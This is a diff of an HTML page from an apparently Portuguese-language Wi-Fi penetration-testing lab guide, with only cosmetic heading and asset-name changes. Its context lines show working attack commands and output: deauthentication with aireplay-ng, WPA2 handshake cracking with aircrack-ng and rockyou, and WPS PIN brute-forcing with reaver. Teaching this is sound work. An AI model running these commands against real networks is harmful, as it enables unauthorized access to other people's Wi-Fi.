@@ -26,12 +26,12 @@
     <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;600;700&display=swap" rel="stylesheet" />
     <link rel="stylesheet" href="/assets/css/terminal.css" />
     <script defer src="/assets/js/terminal.js"></script>
-    <script type="module" crossorigin src="/assets/react/tema-escuro-3Njav-Uw.js"></script>
-    <script type="module" crossorigin src="/assets/react/theme-unb-guia-CTiWz01w.js"></script>
-    <script type="module" crossorigin src="/assets/react/LabCard-CIrHsKL6.js"></script>
-    <script type="module" crossorigin src="/assets/react/main-CEkKiL2k.js"></script>
-    <link rel="stylesheet" crossorigin href="/assets/react/tema-escuro-DuGWq4yj.css">
-    <link rel="stylesheet" crossorigin href="/assets/react/theme-unb-guia-CZF84F4s.css">
+    <script type="module" crossorigin src="/assets/react/tema-escuro-C_NL_TuU.js"></script>
+    <script type="module" crossorigin src="/assets/react/theme-unb-guia-DmrWFYmD.js"></script>
+    <script type="module" crossorigin src="/assets/react/LabCard-BJ1EzWRG.js"></script>
+    <script type="module" crossorigin src="/assets/react/main-wQUfoj7b.js"></script>
+    <link rel="stylesheet" crossorigin href="/assets/react/tema-escuro-DgAbtVt8.css">
+    <link rel="stylesheet" crossorigin href="/assets/react/theme-unb-guia-B5vvdeuv.css">
     <link rel="stylesheet" crossorigin href="/assets/react/main-BaXSbiF1.css">
   </head>
   <body>
@@ -177,7 +177,7 @@ kismet -c wlan0 --alert DEAUTHFLOOD,5,1 --alert APSPOOF,10,60
       </table>
     </div>
 
-    <h3>Passo 1 - ativar monitor mode</h3>
+    <h3><span class="num-item">1</span>Ativar monitor mode</h3>
     <pre><code><span class="cm"># Encerrar processos que conflitam com o monitor mode</span>
 airmon-ng check kill
 
@@ -187,7 +187,7 @@ airmon-ng start wlan0
 <span class="cs">✓ Processos encerrados: NetworkManager, wpa_supplicant
 ✓ Interface de monitor criada: wlan0mon</span></code></pre>
 
-    <h3>Passo 2 - escanear redes</h3>
+    <h3><span class="num-item">2</span>Escanear redes</h3>
     <pre><code><span class="cm"># Escanear bandas 2.4 GHz e 5 GHz e salvar captura</span>
 airodump-ng wlan0mon --band abg -w captura --output-format pcap
 
@@ -196,7 +196,7 @@ airodump-ng wlan0mon --band abg -w captura --output-format pcap
  AA:BB:CC:44:55:66  36  -55  WPA3   LabRouter</span>
 <span class="cw"> AA:BB:CC:77:88:99   1  -78  WEP    OldRouter     ← crack em minutos</span></code></pre>
 
-    <h3>Passo 3 - capturar handshake WPA2</h3>
+    <h3><span class="num-item">3</span>Capturar handshake WPA2</h3>
     <pre><code><span class="cm"># Focar em canal e BSSID do alvo</span>
 airodump-ng -c 6 --bssid AA:BB:CC:11:22:33 -w handshake wlan0mon
 
@@ -206,7 +206,7 @@ aireplay-ng -0 5 -a AA:BB:CC:11:22:33 -c DD:EE:FF:00:11:22 wlan0mon
 <span class="cw">Enviando 5 frames de DeAuth direcionados...</span>
 <span class="cs">WPA handshake: AA:BB:CC:11:22:33  ← capturado com sucesso</span></code></pre>
 
-    <h3>Passo 4 - tentativa de recuperação da chave por dicionário</h3>
+    <h3><span class="num-item">4</span>Tentativa de recuperação da chave por dicionário</h3>
     <pre><code><span class="cm"># Testar senhas do wordlist rockyou contra o handshake capturado</span>
 aircrack-ng -w /usr/share/wordlists/rockyou.txt handshake-01.cap
 
@@ -232,7 +232,7 @@ aircrack-ng -b AA:BB:CC:77:88:99 captura-01.cap
       Roteadores com WPS ativo são, portanto, suscetíveis a ataques de força bruta.
     </p>
 
-    <h3>Passo 1 - verificar roteadores com WPS ativo</h3>
+    <h3><span class="num-item">1</span>Verificar roteadores com WPS ativo</h3>
     <pre><code><span class="cm"># Listar APs com WPS e status de bloqueio</span>
 wash -i wlan0mon --ignore-fcs
 
@@ -240,7 +240,7 @@ wash -i wlan0mon --ignore-fcs
 <span class="cs"> AA:BB:CC:11:22:33   6  -62  2.0  No   TargetRouter   ← WPS ativo e desbloqueado</span>
 <span class="cw"> AA:BB:CC:44:55:66  36  -55  2.0  Yes  LabRouter      ← WPS bloqueado após tentativas</span></code></pre>
 
-    <h3>Passo 2 - brute-force do PIN WPS</h3>
+    <h3><span class="num-item">2</span>Brute-force do PIN WPS</h3>
     <pre><code><span class="cm"># -vv = verbose | --delay = pausa entre tentativas para evitar lockout</span>
 reaver -i wlan0mon -b AA:BB:CC:11:22:33 -vv --delay 1 --no-associate
 
@@ -250,7 +250,7 @@ reaver -i wlan0mon -b AA:BB:CC:11:22:33 -vv --delay 1 --no-associate
 <span class="cs">[+] WPS PIN: '87654321'
 [+] WPA PSK: 'MinhaRedeFibra2024'</span></code></pre>
 
-    <h3>Passo 3 - Pixie Dust attack (ataque offline, muito mais rápido)</h3>
+    <h3><span class="num-item">3</span>Pixie Dust attack (ataque offline, muito mais rápido)</h3>
     <p>
       O ataque Pixie Dust explora a geração fraca de nonces aleatórios em chips vulneráveis
       (Ralink, Broadcom, Realtek antigos). Em vez de testar PINs sequencialmente, a chave é
